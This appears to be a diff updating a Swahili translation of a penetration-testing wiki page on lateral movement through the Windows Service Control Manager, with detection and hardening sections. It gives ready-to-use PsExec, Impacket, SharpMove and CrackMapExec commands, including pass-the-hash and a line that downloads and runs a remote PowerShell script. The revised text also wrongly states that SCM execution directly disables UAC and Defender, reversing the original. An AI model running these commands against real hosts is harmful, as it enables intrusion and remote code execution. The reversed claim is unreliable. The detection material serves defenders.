@@ -1,28 +1,28 @@
-# Utekelezaji wa Huduma wa Mbali (PsExec, WinExec, ScExec, SMBExec, SCMExec)
+# <span class="translation-source-anchor" id="remote-service-execution-psexec-winexec-scexec-smbexec-scmexec"></span>Utekelezaji wa Huduma za Mbali (PsExec, WinExec, ScExec, SMBExec, SCMExec)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Hufanyaje kazi
+## <span class="translation-source-anchor" id="how-do-they-work"></span>Hufanya kazi vipi
 
-Mbinu hizi hutumia vibaya Windows Service Control Manager (SCM) kwa mbali kupitia SMB/RPC ili kutekeleza amri kwenye host lengwa. Service Control Manager Remote Protocol (SCMR) ni kiolesura kinachotumia RPC kwa ajili ya kusanidi na kudhibiti huduma za Windows kwenye kompyuta ya mbali. Kwa ruhusa za kutosha, operator anaweza kuunda upya au kusanidi huduma ambayo njia yake ya binary ina amri, kisha aanzishe huduma hiyo ili kutekeleza amri hiyo kwa mbali.<sup>[[5]](#references)</sup> Mtiririko wa kawaida ni:
+Mbinu hizi hutumia vibaya Kidhibiti cha Huduma za Windows (SCM) kwa mbali kupitia SMB/RPC ili kutekeleza amri kwenye kompyuta lengwa. Itifaki ya Mbali ya Kidhibiti cha Huduma (SCMR) ni kiolesura kinachotumia RPC kwa ajili ya kusanidi na kudhibiti huduma za Windows kwenye kompyuta ya mbali. Kwa ruhusa za kutosha, mtumiaji anaweza kuunda au kusanidi upya huduma ambayo njia yake ya binary ina amri, kisha kuanzisha huduma hiyo ili kuitekeleza kwa mbali.<sup>[[5]](#references)</sup> Mtiririko wa kawaida ni:
 
-1. Thibitisha utambulisho kwenye target kupitia SMB/RPC (TCP/445); fikia share ya ADMIN$ ikiwa variant iliyochaguliwa inahitaji kuweka faili au kupata matokeo hapo.
-2. Nakili executable au bainisha command line ya LOLBAS ambayo huduma itatekeleza.
-3. Unda huduma kwa mbali kupitia SCM (MS-SCMR over \PIPE\svcctl) inayoelekeza kwenye amri au binary hiyo.
-4. Anzisha huduma ili kutekeleza payload na, kwa hiari, kunasa stdin/stdout kupitia named pipe.
-5. Simamisha huduma na ufanye usafishaji (futa huduma na binary zozote zilizowekwa).
+1. Thibitisha utambulisho kwenye lengwa kupitia SMB/RPC (TCP/445); fikia ushiriki wa ADMIN$ wakati aina iliyochaguliwa inahitaji kuweka faili kwa muda au kupata matokeo hapo.
+2. Nakili faili ya kutekelezeka au bainisha mstari wa amri wa LOLBAS ambao huduma itatekeleza.
+3. Unda huduma kwa mbali kupitia SCM (MS-SCMR kupitia \PIPE\svcctl) inayoelekeza kwenye amri au binary hiyo.
+4. Anzisha huduma ili kutekeleza payload na, kwa hiari, kunasa stdin/stdout kupitia bomba lenye jina.
+5. Simamisha huduma na usafishe (futa huduma na binary zozote zilizowekwa).
 
-Mahitaji/vigezo vya awali:
-- Local Administrator kwenye target (SeCreateServicePrivilege) au ruhusa za wazi za kuunda huduma kwenye target.
-- SMB (445) iweze kufikiwa na Remote Service Management iruhusiwe kupitia firewall ya host; ADMIN$ lazima ipatikane kwa variants zinazotumia kuweka faili au kupata matokeo.
-- UAC Remote Restrictions: kwa kutumia akaunti za local, uchujaji wa token unaweza kuzuia admin kuingia kupitia mtandao, isipokuwa ukitumia akaunti ya Administrator iliyojengewa ndani au LocalAccountTokenFilterPolicy=1.
-- Kerberos dhidi ya NTLM: kutumia hostname/FQDN huwezesha Kerberos; kuunganisha kwa IP mara nyingi hurudi kutumia NTLM (na kunaweza kuzuiwa katika mazingira yaliyofanyiwa hardening).
+Requirements/prereqs:
+- Msimamizi wa Ndani kwenye lengwa (SeCreateServicePrivilege) au ruhusa za wazi za kuunda huduma kwenye lengwa.
+- SMB (445) inaweza kufikiwa na Usimamizi wa Huduma za Mbali umeruhusiwa kupitia ngome ya kompyuta; ADMIN$ lazima ipatikane kwa aina zinazoitumia kuweka faili kwa muda au kupata matokeo.
+- Vizuizi vya Mbali vya UAC: kwa akaunti za ndani, uchujaji wa tokeni unaweza kuzuia haki za msimamizi kupitia mtandao isipokuwa utumie akaunti ya Msimamizi iliyojengewa ndani au LocalAccountTokenFilterPolicy=1.
+- Kerberos dhidi ya NTLM: kutumia jina la kompyuta/FQDN huwezesha Kerberos; kuunganisha kwa kutumia IP mara nyingi hurudi kwenye NTLM (na huenda kukazuiwa katika mazingira yaliyofanyiwa uimarishaji wa usalama).
 
-Ikiwa akaunti ya huduma haijabainishwa, `CreateService` hutumia `LocalSystem`, ambayo ina ruhusa nyingi za local. Hii inaeleza athari kubwa ya utekelezaji wa SCM uliofanikiwa. Hii haizimi UAC au Microsoft Defender yenyewe: mpigaji bado anahitaji ruhusa za SCM za mbali, na vidhibiti vya endpoint vinaweza kukagua au kuzuia huduma au payload.<sup>[[7]](#references)</sup><sup>[[8]](#references)</sup>
+Ikiwa hakuna akaunti ya huduma iliyobainishwa, `CreateService` hutumia `LocalSystem`, ambayo ina haki nyingi za ndani. Hii inaeleza athari kubwa ya utekelezaji wa SCM uliofanikiwa. Huzima UAC au Microsoft Defender moja kwa moja; mpigaji bado anahitaji haki za SCM za mbali, na vidhibiti vya vituo vya mwisho vinaweza kukagua au kuzuia huduma au payload.<sup>[[7]](#references)</sup><sup>[[8]](#references)</sup>
 
-### ScExec/WinExec ya Mwongozo kupitia sc.exe
+### <span class="translation-source-anchor" id="manual-scexecwinexec-via-scexe"></span>ScExec/WinExec kwa mikono kupitia sc.exe
 
-Ifuatayo inaonyesha mbinu ya msingi ya kuunda huduma. Image ya huduma inaweza kuwa EXE iliyowekwa au LOLBAS kama cmd.exe au powershell.exe.
+Ifuatayo inaonyesha mbinu ya msingi ya kuunda huduma. Picha ya huduma inaweza kuwa EXE iliyowekwa au LOLBAS kama cmd.exe au powershell.exe.
 
 ```cmd
 :: Execute a one-liner without dropping a binary
@@ -37,17 +37,17 @@ sc.exe \\TARGET start HTSvc
 sc.exe \\TARGET delete HTSvc
 ```
 
-Maelezo:
-- Tarajia hitilafu ya timeout unapoanzisha EXE isiyo service; utekelezaji bado hutokea.
-- Ili kubaki OPSEC-friendly zaidi, pendelea amri zisizo na faili (cmd /c, powershell -enc) au ufute artifacts zilizodondoshwa.
+Notes:
+- Tarajia hitilafu ya muda kuisha unapoanzisha EXE isiyo ya huduma; utekelezaji bado hutokea.
+- Ili kuwa rafiki zaidi kwa OPSEC, pendelea amri zisizo na faili (cmd /c, powershell -enc) au ufute mabaki yaliyowekwa.
 
-Pata hatua za kina zaidi hapa: https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/<sup>[[3]](#references)</sup>
+Pata hatua za kina zaidi katika: https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/<sup>[[3]](#references)</sup>
 
-## Zana na mifano
+## <span class="translation-source-anchor" id="tooling-and-examples"></span>Zana na mifano
 
-### Sysinternals PsExec.exe
+### <span class="translation-source-anchor" id="sysinternals-psexecexe"></span>PsExec.exe ya Sysinternals
 
-- Zana ya kawaida ya admin inayotumia SMB kudondosha PSEXESVC.exe kwenye ADMIN$, kusakinisha service ya muda (jina chaguomsingi PSEXESVC), na kupeleka I/O kupitia named pipes.
+- Zana la kawaida la usimamizi linalotumia SMB kuweka PSEXESVC.exe kwenye ADMIN$, kusakinisha huduma ya muda (jina chaguomsingi PSEXESVC), na kuelekeza I/O kupitia mabomba yenye majina.
 - Mifano ya matumizi:<sup>[[1]](#references)</sup>
 
 ```cmd
@@ -61,18 +61,18 @@ PsExec64.exe -accepteula \\HOST -u DOMAIN\user -p 'Passw0rd!' cmd.exe /c whoami 
 PsExec64.exe -accepteula \\HOST -r WinSvc$ -s cmd.exe /c ipconfig
 ```
 
-- Unaweza kuzindua moja kwa moja kupitia WebDAV kutoka Sysinternals Live:
+- Unaweza kuizindua moja kwa moja kutoka Sysinternals Live kupitia WebDAV:
 
 ```cmd
 \\live.sysinternals.com\tools\PsExec64.exe -accepteula \\HOST -s cmd.exe /c whoami
 ```
 
 OPSEC
-- Huacha matukio ya kusakinisha/kuondoa service (jina la service mara nyingi ni PSEXESVC isipokuwa -r itumike) na huunda C:\Windows\PSEXESVC.exe wakati wa utekelezaji.
+- Huacha matukio ya kusakinisha/kuondoa huduma (jina la huduma mara nyingi ni PSEXESVC isipokuwa -r itumike) na huunda C:\Windows\PSEXESVC.exe wakati wa utekelezaji.
 
-### Impacket psexec.py (inafanana na PsExec)
+### <span class="translation-source-anchor" id="impacket-psexecpy-psexec-like"></span>Impacket psexec.py (inayofanana na PsExec)
 
-- Hutumia service iliyopachikwa inayofanana na RemCom. Huacha binary ya service ya muda (mara nyingi yenye jina nasibu) kupitia ADMIN$, huunda service (kwa kawaida RemComSvc) na kuelekeza I/O kupitia named pipe.
+- Hutumia huduma iliyopachikwa inayofanana na RemCom. Huweka faili ya muda ya huduma (mara nyingi ikiwa na jina la nasibu) kupitia ADMIN$, huunda huduma (chaguomsingi mara nyingi ni RemComSvc), na kuelekeza I/O kupitia bomba lenye jina.
 
 ```bash
 # Password auth
@@ -88,7 +88,7 @@ psexec.py -k -no-pass -dc-ip 10.0.0.10 DOMAIN/user@host.domain.local cmd.exe
 psexec.py -service-name HTSvc -codec utf-8 DOMAIN/user:Password@HOST powershell -nop -w hidden -c "iwr http://10.10.10.1/a.ps1|iex"
 ```
 
-Kwenye Kali, mifano ya Impacket inaweza kupatikana katika `/usr/share/doc/python3-impacket/examples/`. Ikiwa hakuna nenosiri lililotolewa, zana huomba uweke moja. `-k` ya Impacket huomba uthibitishaji wa Kerberos badala ya NTLM, kwa kawaida ikitumia akiba ya sasa ya vitambulisho au vitambulisho vilivyotolewa.
+Kwenye Kali, mifano ya Impacket inaweza kupatikana kwenye `/usr/share/doc/python3-impacket/examples/`. Ikiwa hakuna nenosiri lililotolewa, zana itaomba moja. `-k` ya Impacket huomba uthibitishaji wa Kerberos badala ya NTLM, kwa kawaida kwa kutumia akiba ya sasa ya vitambulisho au vitambulisho vilivyotolewa.
 
 ```bash
 #If no password is provided, it will be prompted
@@ -99,81 +99,81 @@ psexec \\192.168.122.66 -u Administrator -p '<password>' # Sysinternals PsExec p
 ```
 
 Mabaki
-- EXE ya muda katika C:\Windows\ (herufi nasibu 8). Jina la service kwa chaguomsingi ni RemComSvc, isipokuwa libadilishwe.
+- Faili ya muda ya EXE kwenye C:\Windows\ (herufi 8 za nasibu). Jina la huduma ni RemComSvc kwa chaguomsingi, isipokuwa libadilishwe.
 
 ### Impacket smbexec.py (SMBExec)
 
-- Huunda service ya muda inayozindua cmd.exe na kutumia named pipe kwa I/O. Kwa kawaida huepuka kuweka payload kamili ya EXE kwenye diski; utekelezaji wa amri huwa wa mwingiliano kwa kiasi.
+- Huunda huduma ya muda inayozindua cmd.exe na kutumia bomba lenye jina kwa I/O. Kwa kawaida huepuka kuweka malipo kamili ya EXE; utekelezaji wa amri huwa wa mwingiliano kwa kiasi.
 
 ```bash
 smbexec.py DOMAIN/user:Password@HOST
 smbexec.py -hashes LMHASH:NTHASH DOMAIN/user@HOST
 ```
 
-### SharpLateral and SharpMove
+### <span class="translation-source-anchor" id="sharplateral-and-sharpmove"></span>SharpLateral na SharpMove
 
-- [SharpLateral](https://github.com/mertdas/SharpLateral) (C#) hutekeleza mbinu kadhaa za lateral movement, ikiwemo exec inayotegemea huduma.
+- [SharpLateral](https://github.com/mertdas/SharpLateral) (C#) hutekeleza mbinu kadhaa za kusogea kati ya mifumo, zikiwemo utekelezaji unaotegemea huduma.
 
 ```cmd
 SharpLateral.exe redexec HOSTNAME C:\\Users\\Administrator\\Desktop\\malware.exe.exe malware.exe ServiceName
 ```
 
-- [SharpMove](https://github.com/0xthirteen/SharpMove) inaunga mkono utekelezaji wa mbali unaotumia uthibitishaji kupitia SCM na mbinu nyingine kadhaa za Windows, ikiwemo kurekebisha/kuunda huduma.
+- [SharpMove](https://github.com/0xthirteen/SharpMove) hutumia SCM na mifumo mingine kadhaa ya Windows kutekeleza kwa mbali kwa uthibitishaji, ikiwemo kurekebisha/kuunda huduma.
 
 ```cmd
 SharpMove.exe action=modsvc computername=remote.host.local command="C:\windows\temp\payload.exe" amsi=true servicename=TestService
 SharpMove.exe action=startservice computername=remote.host.local servicename=TestService
 ```
 
-- Unaweza pia kutumia CrackMapExec kutekeleza kupitia backends tofauti (psexec/smbexec/wmiexec):
+- Unaweza pia kutumia CrackMapExec kutekeleza kupitia mifumo tofauti ya nyuma (psexec/smbexec/wmiexec):
 
 ```bash
 cme smb HOST -u USER -p PASS -x "whoami" --exec-method psexec
 cme smb HOST -u USER -H NTHASH -x "ipconfig /all" --exec-method smbexec
 ```
 
-#### SCMExec with SharpMove
+#### <span class="translation-source-anchor" id="scmexec-with-sharpmove"></span>SCMExec kwa kutumia SharpMove
 
-Kitendo cha SCM huunda huduma inayoitwa `WindowsDebug` na kuielekeza kwenye payload ambayo tayari ipo kwenye hosti ya mbali.<sup>[[6]](#references)</sup>
+Kitendo cha SCM huunda huduma inayoitwa `WindowsDebug` na kuielekeza kwenye malipo ambayo tayari yapo kwenye seva pangishi ya mbali.<sup>[[6]](#references)</sup>
 
 ```powershell
 SharpMove.exe action=scm computername=remote.host.local command="C:\windows\temp\payload.exe" servicename=WindowsDebug amsi=true
 ```
 
-## OPSEC, ugunduzi na mabaki
+## <span class="translation-source-anchor" id="opsec-detection-and-artifacts"></span>OPSEC, ugunduzi na mabaki
 
-Mabaki ya kawaida kwenye host/network unapotumia mbinu zinazofanana na PsExec:
-- Security 4624 (Logon Type 3) na 4672 (Special Privileges) kwenye target, kwa akaunti ya admin iliyotumika.
-- Security 5140/5145 File Share na File Share Detailed events zinazoonyesha ufikiaji wa ADMIN$ na uundaji/uandikaji wa service binaries (kwa mfano, PSEXESVC.exe au .exe ya herufi 8 isiyojulikana).
-- **System** 7045 kutoka Service Control Manager inayoonyesha usakinishaji wa service kwenye target: majina kama PSEXESVC, RemComSvc, au custom (`-r` / `-service-name`). Hii inathibitisha kuwa service ilisakinishwa, si kwamba image yake ilitekelezwa. Linganisha timestamp na image path yake na process events au service-image prefetch entry inayolingana, inapopatikana.<sup>[[4]](#references)</sup>
-- Sysmon 1 (Process Create) kwa services.exe au service image, 3 (Network Connect), 11 (File Create) ndani ya C:\Windows\, na 17/18 (Pipe Created/Connected) kwa pipes kama \\.\pipe\psexesvc, \\.\pipe\remcom_*, au zinazofanana zenye majina nasibu.
-- Mabaki ya Registry ya Sysinternals EULA: HKCU\Software\Sysinternals\PsExec\EulaAccepted=0x1 kwenye host ya operator (ikiwa hayakuzimwa).
+Mabaki ya kawaida kwenye seva pangishi/mtandao unapotumia mbinu zinazofanana na PsExec:
+- Matukio ya Usalama 4624 (Aina ya Kuingia 3) na 4672 (Haki Maalum) kwenye lengwa kwa akaunti ya msimamizi iliyotumika.
+- Matukio ya Usalama 5140/5145 ya Kushiriki Faili na Maelezo ya Kina ya Kushiriki Faili yanayoonyesha ufikiaji wa ADMIN$ na uundaji/uandikaji wa faili za huduma (kwa mfano, PSEXESVC.exe au faili ya .exe yenye herufi 8 za nasibu).
+- **Mfumo** 7045 kutoka kwa Kidhibiti Huduma kwa ajili ya kusakinisha huduma kwenye lengwa: majina kama PSEXESVC, RemComSvc, au jina maalum (`-r` / `-service-name`). Hii inathibitisha kuwa huduma ilisakinishwa, si kwamba faili yake ya programu ilitekelezwa. Linganisheni muhuri wake wa muda na njia ya picha na matukio ya michakato au ingizo linalolingana la kupata mapema picha ya huduma, linapopatikana.<sup>[[4]](#references)</sup>
+- Sysmon 1 (Uundaji wa Mchakato) kwa services.exe au picha ya huduma, 3 (Muunganisho wa Mtandao), 11 (Uundaji wa Faili) katika C:\Windows\, 17/18 (Bomba Limeundwa/Limeunganishwa) kwa mabomba kama vile \\.\pipe\psexesvc, \\.\pipe\remcom_*, au majina yanayobadilika nasibu.
+- Kipengee cha usajili kwa EULA ya Sysinternals: HKCU\Software\Sysinternals\PsExec\EulaAccepted=0x1 kwenye mashine ya mwendeshaji (ikiwa halijazimwa).
 
-Mawazo ya kutafuta
-- Toa tahadhari kwa usakinishaji wa service ambapo ImagePath inajumuisha cmd.exe /c, powershell.exe, au maeneo ya TEMP.
-- Tafuta uundaji wa process ambapo ParentImage ni C:\Windows\PSEXESVC.exe au process zilizo chini ya services.exe zinazotumia LOCAL SYSTEM kutekeleza shells.
-- Weka alama kwa named pipes zinazoishia na -stdin/-stdout/-stderr au majina ya pipe yanayotambulika ya PsExec clone.
+Mawazo ya kutafuta vitisho
+- Toa tahadhari kuhusu usakinishaji wa huduma ambapo ImagePath ina cmd.exe /c, powershell.exe, au maeneo ya TEMP.
+- Tafuta uundaji wa michakato ambapo ParentImage ni C:\Windows\PSEXESVC.exe au michakato tanzu ya services.exe inayoendeshwa kama LOCAL SYSTEM na kutekeleza shell.
+- Weka alama kwa mabomba yenye majina yanayoishia na -stdin/-stdout/-stderr au majina ya mabomba yanayotambulika ya nakala za PsExec.
 
-## Kutatua matatizo ya kawaida
-- Access is denied (5) wakati wa kuunda services: huenda akaunti si local admin kweli, kuna vizuizi vya UAC remote kwa akaunti za local, au EDR inazuia mabadiliko kwenye service binary path.
-- The network path was not found (53) au imeshindwa kuunganisha kwenye ADMIN$: firewall inazuia SMB/RPC au admin shares zimezimwa.
-- Kerberos inashindwa lakini NTLM imezuiwa: unganisha kwa kutumia hostname/FQDN (si IP), hakikisha SPNs ziko sahihi, au toa -k/-no-pass pamoja na tickets unapotumia Impacket.
-- Muda wa kuanzisha service unaisha lakini payload ilitekelezwa: hili linatarajiwa ikiwa si service binary halisi; hifadhi matokeo kwenye faili au tumia smbexec kwa I/O ya moja kwa moja.
+## <span class="translation-source-anchor" id="troubleshooting-common-failures"></span>Utatuzi wa matatizo ya hitilafu za kawaida
+- Ufikiaji umekataliwa (5) wakati wa kuunda huduma: akaunti si msimamizi wa ndani kwa kweli, vizuizi vya mbali vya UAC kwa akaunti za ndani, au ulinzi wa EDR dhidi ya kuchezea njia ya jozi ya huduma.
+- `The network path was not found (53)` au haikuweza kuunganishwa na ADMIN$: ngome inazuia SMB/RPC au ushiriki wa msimamizi umezimwa.
+- Kerberos inashindwa lakini NTLM imezuiwa: unganisha kwa kutumia jina la seva/FQDN (si anwani ya IP), hakikisha SPN ziko sahihi, au tumia -k/-no-pass pamoja na tiketi unapotumia Impacket.
+- Huduma inaisha muda wa kusubiri wakati wa kuanza lakini mzigo wa programu umeendeshwa: hili linatarajiwa ikiwa si faili halisi ya jozi ya huduma; hifadhi matokeo kwenye faili au tumia smbexec kwa I/O ya moja kwa moja.
 
-## Vidokezo vya kuimarisha usalama
-- Windows 11 24H2 na Windows Server 2025 huhitaji SMB signing kwa chaguomsingi kwa miunganisho ya outbound (na miunganisho ya inbound ya Windows 11). Hili halizuii matumizi halali ya PsExec yenye creds halali, lakini huzuia matumizi mabaya ya SMB relay isiyosainiwa na linaweza kuathiri vifaa visivyotumia signing.<sup>[[2]](#references)</sup>
-- Uzuiaji mpya wa NTLM wa SMB client (Windows 11 24H2/Server 2025) unaweza kuzuia fallback ya NTLM unapounganisha kwa kutumia IP au kwenye servers zisizotumia Kerberos. Katika mazingira yaliyoimarishwa, hili litazuia PsExec/SMBExec inayotegemea NTLM; tumia Kerberos (hostname/FQDN) au sanidi exceptions ikiwa inahitajika kihalali.<sup>[[2]](#references)</sup>
-- Kanuni ya ruhusa za kiwango cha chini zaidi: punguza uanachama wa local admin, pendelea Just-in-Time/Just-Enough Admin, tekeleza LAPS, na fuatilia/toa tahadhari kuhusu usakinishaji wa service wa 7045.
+## <span class="translation-source-anchor" id="hardening-notes"></span>Vidokezo vya kuimarisha usalama
+- Windows 11 24H2 na Windows Server 2025 zinahitaji sahihi ya SMB kwa chaguomsingi kwa miunganisho inayotoka (na miunganisho inayoingia kwenye Windows 11). Hili halizuii matumizi halali ya PsExec yenye vitambulisho halali, lakini huzuia matumizi mabaya ya uhamishaji wa SMB usio na sahihi na huenda likaathiri vifaa visivyotumia sahihi.<sup>[[2]](#references)</sup>
+- Uzuiaji mpya wa NTLM wa kiteja cha SMB (Windows 11 24H2/Server 2025) unaweza kuzuia kurejelea NTLM wakati wa kuunganisha kwa anwani ya IP au kwenye seva zisizo za Kerberos. Katika mazingira yaliyoimarishwa kiusalama, hili litavuruga PsExec/SMBExec zinazotumia NTLM; tumia Kerberos (jina la seva/FQDN) au sanidi vighairi iwapo vinahitajika kihalali.<sup>[[2]](#references)</sup>
+- Kanuni ya ruhusa za chini kabisa: punguza uanachama wa wasimamizi wa ndani, pendelea ruhusa za msimamizi za Just-in-Time/Just-Enough, tekeleza LAPS, na fuatilia/toa tahadhari kuhusu usakinishaji wa huduma wa tukio 7045.
 
-## Tazama pia
+## <span class="translation-source-anchor" id="see-also"></span>Tazama pia
 
-- Utekelezaji wa mbali unaotegemea WMI (mara nyingi hauachi faili):
+- Utekelezaji wa mbali unaotumia WMI (mara nyingi bila faili):
 
 {{#ref}}
 ./wmiexec.md
 {{#endref}}
 
-- Utekelezaji wa mbali unaotegemea WinRM:
+- Utekelezaji wa mbali unaotumia WinRM:
 
 {{#ref}}
 ./winrm.md
@@ -182,12 +182,12 @@ Mawazo ya kutafuta
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [PsExec - Sysinternals | Microsoft Learn](https://learn.microsoft.com/sysinternals/downloads/psexec)
-- [2] [Kuimarisha usalama wa SMB katika Windows Server 2025 na Windows 11](https://techcommunity.microsoft.com/blog/filecab/smb-security-hardening-in-windows-server-2025--windows-11/4226591)
-- [3] [Kutumia Credentials Kumiliki Windows Boxes - Sehemu ya 2 (PSExec na Services)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/)
-- [4] [Microsoft – Kutatua tatizo la kuwashwa upya kusikotarajiwa kwa kutumia system event logs](https://learn.microsoft.com/en-us/troubleshoot/windows-server/performance/troubleshoot-unexpected-reboots-system-event-logs)
-- [5] [Microsoft Open Specifications - Muhtasari wa Service Control Manager Remote Protocol](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-scmr/d5bd5712-fa64-44bf-9433-3651f6a5ce97)
-- [6] [GitHub - SharpMove](https://github.com/0xthirteen/SharpMove)
-- [7] [Microsoft Learn - Akaunti ya LocalSystem](https://learn.microsoft.com/en-us/windows/win32/services/localsystem-account)
-- [8] [Microsoft Learn - Function ya `CreateService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)
+- [2] [Uimarishaji wa usalama wa SMB katika Windows Server 2025 na Windows 11](https://techcommunity.microsoft.com/blog/filecab/smb-security-hardening-in-windows-server-2025--windows-11/4226591)
+- [3] [Kutumia Vitambulisho Kumiliki Kompyuta za Windows - Sehemu ya 2 (PSExec na Huduma)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/)
+- [4] [Microsoft – Kutatua tatizo la kuwasha upya bila kutarajiwa kwa kutumia kumbukumbu za matukio ya mfumo](https://learn.microsoft.com/en-us/troubleshoot/windows-server/performance/troubleshoot-unexpected-reboots-system-event-logs)
+- [5] [Vipimo Vilivyo Wazi vya Microsoft - Muhtasari wa Itifaki ya Mbali ya Kidhibiti cha Huduma](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-scmr/d5bd5712-fa64-44bf-9433-3651f6a5ce97)
+- [6] [GitHub – SharpMove](https://github.com/0xthirteen/SharpMove)
+- [7] [Microsoft Learn – akaunti ya LocalSystem](https://learn.microsoft.com/en-us/windows/win32/services/localsystem-account)
+- [8] [Microsoft Learn – kitendakazi cha `CreateService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)
 
 {{#include ../../banners/hacktricks-training.md}}
